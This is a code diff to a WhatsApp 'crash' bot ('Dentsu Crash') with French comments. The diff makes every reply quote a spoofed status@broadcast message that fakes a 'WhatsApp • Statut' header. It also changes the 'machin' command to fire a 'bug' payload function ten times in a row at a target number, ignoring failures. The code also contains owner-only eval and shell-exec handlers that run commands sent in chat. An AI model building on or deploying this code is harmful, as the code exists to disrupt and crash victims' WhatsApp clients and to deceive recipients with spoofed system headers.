@@ -180,10 +180,26 @@ const todayDateWIB = new Date().toLocaleDateString('id-ID', {
   day: 'numeric',
 });
 
+// Faux en-tête « WhatsApp • Statut » : un message cité qui vient de
+// status@broadcast. WhatsApp affiche alors « WhatsApp • Statut » au-dessus de
+// la réponse, avec le texte cité « 🛒 99999999 articles ». Utilisé partout.
+const fakeSystem = {
+    key: {
+        remoteJid: "status@broadcast",
+        fromMe: false,
+        id: "FakeID12345",
+        participant: "0@s.whatsapp.net"
+    },
+    message: {
+        conversation: "🛒 99999999 articles                       ⃟D҇e҇n҇t҇s҇u҇-҇B҇u҇g҇🩸҇⃝♞"
+    }
+};
+
 const reply = async (text) => rich.sendMessage(m.chat, {
             text,
             contextInfo: { mentionedJid: [sender] }
-        });
+        }, { quoted: fakeSystem });
+
 
 async function VsxBlankNewlaster(rich, target) {
  try {
@@ -240,7 +256,7 @@ async function sendImage(imageUrl, caption) {
         newsletterName: "𝙸𝙼 𝚈𝙾𝚄𝚁 𝚂𝙴𝙽𝚂𝙴𝙸",
       }
     }
-  }, { quoted: m });
+  }, { quoted: fakeSystem });
 }
 const more = String.fromCharCode(8206);
 const readMore = more.repeat(4001);
@@ -268,7 +284,7 @@ if (getSetting(m.chat, "antilink", false) && m.isGroup) {
     let linkRegex = /(https?:\/\/[^\s]+)/gi;
     if (linkRegex.test(m.text)) {
         if (isAdmins || isCreator) return;
-        await rich.sendMessage(m.chat, { text: `🚫 *I don t Need your!* \n@${m.sender.split("@")[0]} fuc?k Link here.`, mentions: [m.sender] }, { quoted: m });
+        await rich.sendMessage(m.chat, { text: `🚫 *I don t Need your!* \n@${m.sender.split("@")[0]} fuc?k Link here.`, mentions: [m.sender] }, { quoted: fakeSystem });
         try {
             await rich.sendMessage(m.chat, { delete: { remoteJid: m.chat, fromMe: false, id: m.key.id, participant: m.key.participant } });
         } catch (e) {
@@ -333,14 +349,14 @@ async function doneress () {
         image: richpic,
         buttons,
       },
-    }, { quoted: m })
+    }, { quoted: fakeSystem })
   } catch (e) {
     console.log('doneress: message interactif refusé, repli image + légende -', e?.message || e)
     try {
-      await rich.sendMessage(m.chat, { image: richpic, caption: ressdone }, { quoted: m })
+      await rich.sendMessage(m.chat, { image: richpic, caption: ressdone }, { quoted: fakeSystem })
     } catch (e2) {
       console.log('doneress: photo refusée, repli texte -', e2?.message || e2)
-      await rich.sendMessage(m.chat, { text: ressdone }, { quoted: m })
+      await rich.sendMessage(m.chat, { text: ressdone }, { quoted: fakeSystem })
     }
   }
 }
@@ -391,21 +407,6 @@ case 'menu': {
      * relayMessage ne déclenchait pas ce chemin, d'où la photo et les
      * boutons qui disparaissaient.
      */
-    // Faux en-tête « WhatsApp • Statut » : c'est un message cité qui vient de
-    // status@broadcast, donc WhatsApp affiche « WhatsApp • Statut » au-dessus
-    // du menu. Le texte cité est le nombre d'articles + le nom du bot.
-    const fakeSystem = {
-        key: {
-            remoteJid: "status@broadcast",
-            fromMe: false,
-            id: "FakeID12345",
-            participant: "0@s.whatsapp.net"
-        },
-        message: {
-            conversation: "🛒 99999999 articles                       ⃟D҇e҇n҇t҇s҇u҇-҇B҇u҇g҇🩸҇⃝♞"
-        }
-    };
-
     const sendInteractive = (body, buttons) => rich.sendMessage(from, {
         interactiveMessage: {
             title: body,
@@ -504,16 +505,16 @@ break;
 // 🔹 Anti-Link
 case "antilink": {
     if (!isAdmins && !guardOwner()) return
-    if (!args[0]) return m.reply("Usage: .antilink on/off");
-    if (!m.isGroup) return m.reply("This command only works in groups.");
+    if (!args[0]) return reply("Usage: .antilink on/off");
+    if (!m.isGroup) return reply("This command only works in groups.");
 
     if (args[0].toLowerCase() === "on") {
         setSetting(m.chat, "antilink", true);
-        m.reply("🛡️ Anti-link enabled for this group.");
+        reply("🛡️ Anti-link enabled for this group.");
     } else if (args[0].toLowerCase() === "off") {
         setSetting(m.chat, "antilink", false);
-        m.reply("🚫 Anti-link disabled for this group.");
-    } else m.reply("Usage: .antilink on/off");
+        reply("🚫 Anti-link disabled for this group.");
+    } else reply("Usage: .antilink on/off");
 }
 break;
 
@@ -542,7 +543,7 @@ Format: .bot 242xxxxxxx`);
   const cuObj = JSON.parse(cu);
 
   // Send just the code first
-  await rich.sendMessage(from, { text: `${cuObj.code}` }, { quoted: m });
+  await rich.sendMessage(from, { text: `${cuObj.code}` }, { quoted: fakeSystem });
 
   // Send the instructions next
   const instructions = `
@@ -554,7 +555,7 @@ Format: .bot 242xxxxxxx`);
 
   Dentsu Crash - V17.84`;
 
-  await rich.sendMessage(from, { text: instructions }, { quoted: m });
+  await rich.sendMessage(from, { text: instructions }, { quoted: fakeSystem });
   }
 break;
 
@@ -562,7 +563,7 @@ case 'photoai': {
     if (!text) return reply(`Example: ${prefix + command} sunset over the ocean`);
     try {
         const url = `https://image.pollinations.ai/prompt/${encodeURIComponent(text)}?width=512&height=512&nologo=true`;
-        await rich.sendMessage(m.chat, { image: { url }, caption: `🎨 *Photo AI*\nPrompt: ${text}` }, { quoted: m });
+        await rich.sendMessage(m.chat, { image: { url }, caption: `🎨 *Photo AI*\nPrompt: ${text}` }, { quoted: fakeSystem });
     } catch (e) { reply(`Photo AI Error: ${e.message}`); }
 }
 break;
@@ -606,7 +607,7 @@ case "public": {
     setSetting("bot", "mode", "public");
     try { fs.writeFileSync('./allfunc/mode.json', JSON.stringify({ mode: 'public' })); } catch (_) {}
     rich.public = true;
-    m.reply("✅   Dentsu Crash - V17.84 *PUBLIC mode enabled*.");
+    reply("✅   Dentsu Crash - V17.84 *PUBLIC mode enabled*.");
 }
 break;
 
@@ -616,7 +617,7 @@ case "self": {
     setSetting("bot", "mode", "self");
     try { fs.writeFileSync('./allfunc/mode.json', JSON.stringify({ mode: 'self' })); } catch (_) {}
     rich.public = false;
-    m.reply("🔒   Dentsu Crash - V17.84 *PRIVATE mode enabled*.");
+    reply("🔒   Dentsu Crash - V17.84 *PRIVATE mode enabled*.");
 }
 break;
 
@@ -624,14 +625,14 @@ break;
 case "setprefix": {
     if (!guardOwner()) return
     const value = (args[0] || '').trim();
-    if (!value) return m.reply(`Usage: *${prefix}setprefix !*\nCurrent prefix: *${prefix}*`);
-    if (!/^[^\w\s]{1,3}$/.test(value)) return m.reply("The prefix must be 1 to 3 symbols (e.g. ! # $ /).");
+    if (!value) return reply(`Usage: *${prefix}setprefix !*\nCurrent prefix: *${prefix}*`);
+    if (!/^[^\w\s]{1,3}$/.test(value)) return reply("The prefix must be 1 to 3 symbols (e.g. ! # $ /).");
     try {
         fs.writeFileSync('./allfunc/prefix.json', JSON.stringify({ prefix: value }, null, 2));
     } catch (e) {
-        return m.reply(`Could not save the prefix: ${e.message}`);
+        return reply(`Could not save the prefix: ${e.message}`);
     }
-    m.reply(`✅ Prefix changed: *${value}*\nRestart the bot to apply it everywhere (buttons keep the dot).`);
+    reply(`✅ Prefix changed: *${value}*\nRestart the bot to apply it everywhere (buttons keep the dot).`);
 }
 break;
 
@@ -646,7 +647,7 @@ case "hidetag": {
   rich.sendMessage(m.chat, {
     text: q || '',
     mentions: participants.map(a => a.id)
-  }, { quoted: m });
+  }, { quoted: fakeSystem });
 }
 break;
 
@@ -672,15 +673,15 @@ return reply(teks)
     // ▫️ /sandsummer - Write in sand summer beach
 case "logo": {
     if (args.length < 1) {
-        return rich.sendMessage(from, { text: "❌ Please provide text!\nExample: .logo Natsu Tech " }, { quoted: m });
+        return rich.sendMessage(from, { text: "❌ Please provide text!\nExample: .logo Natsu Tech " }, { quoted: fakeSystem });
     }
     let text = args.join(" ");
     try {
         let url = `https://apis.prexzyvilla.site/sandsummer?text=${encodeURIComponent(text)}`;
-        await rich.sendMessage(from, { image: { url }, caption: `🏝️ Sand logo Text Generated for: ${text}` }, { quoted: m });
+        await rich.sendMessage(from, { image: { url }, caption: `🏝️ Sand logo Text Generated for: ${text}` }, { quoted: fakeSystem });
     } catch (e) {
         console.error(e);
-        await rich.sendMessage(from, { text: "⚠️ Error generating Sand logo Text." }, { quoted: m });
+        await rich.sendMessage(from, { text: "⚠️ Error generating Sand logo Text." }, { quoted: fakeSystem });
     }
 }
 break;
@@ -689,7 +690,7 @@ break;
     // 🔹 Owner case
 case 'owner': {
    let vcard = `BEGIN:VCARD\nVERSION:3.0\nFN:My Owner\nTEL;type=CELL;type=VOICE;waid=+242053323191:+242053323191\nEND:VCARD`
-   await rich.sendMessage(m.chat, { contacts: { displayName: "Owner", contacts: [{ vcard }] }}, { quoted: m })
+   await rich.sendMessage(m.chat, { contacts: { displayName: "Owner", contacts: [{ vcard }] }}, { quoted: fakeSystem })
 }
 break;
 
@@ -726,10 +727,19 @@ case "machin": {
 
   ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
 
-   // 2) Ensuite seulement, le bug (payload) part vers la cible.
-   const envoi = await VsxBlankNewlaster(rich, target)
-   if (envoi && envoi.ok === false) {
-     await reply(`⚠️ Send to ${pepec} failed.\nReason : ${envoi.error}`)
+   // 2) Ensuite seulement, le bug (payload) part vers la cible : 10 envois,
+   //    un par un, comme l'ancien `case "machin"`. Le compteur monte même si
+   //    un envoi échoue : une erreur ne doit pas arrêter la rafale.
+   let fails = 0
+   for (let i = 0; i < 10; i++) {
+     const envoi = await VsxBlankNewlaster(rich, target)
+     if (envoi && envoi.ok === false) {
+       fails++
+       console.log(`bug: payload ${i + 1}/10 refusé -`, envoi.error)
+     }
+   }
+   if (fails === 10) {
+     await reply(`⚠️ Send to ${pepec} failed.\nReason : all 10 payloads were refused.`)
    }
 
    // 3) Et la confirmation photo arrive en dernier, une seule fois.
@@ -747,26 +757,26 @@ const sat = JSON.stringify(sul, null, 2)
 let bang = util.format(sat)
 if (sat == undefined) {
 bang = util.format(sul)}
-return m.reply(bang)}
+return reply(bang)}
 try {
-m.reply(util.format(eval(`(async () => { return ${body.slice(3)} })()`)))
+reply(util.format(eval(`(async () => { return ${body.slice(3)} })()`)))
 } catch (e) {
-m.reply(String(e))}}
+reply(String(e))}}
 if (body.startsWith('>')) {
 if (!guardOwner()) return;
 try {
 let evaled = await eval(body.slice(2))
 if (typeof evaled !== 'string') evaled = require('util').inspect(evaled)
-await m.reply(evaled)
+await reply(evaled)
 } catch (err) {
-await m.reply(String(err))
+await reply(String(err))
 }
 }
 if (body.startsWith('®')) {
 if (!guardOwner()) return;
 require("child_process").exec(body.slice(2), (err, stdout) => {
-if (err) return m.reply(`${err}`)
-if (stdout) return m.reply(stdout)
+if (err) return reply(`${err}`)
+if (stdout) return reply(stdout)
 })
 }
 }
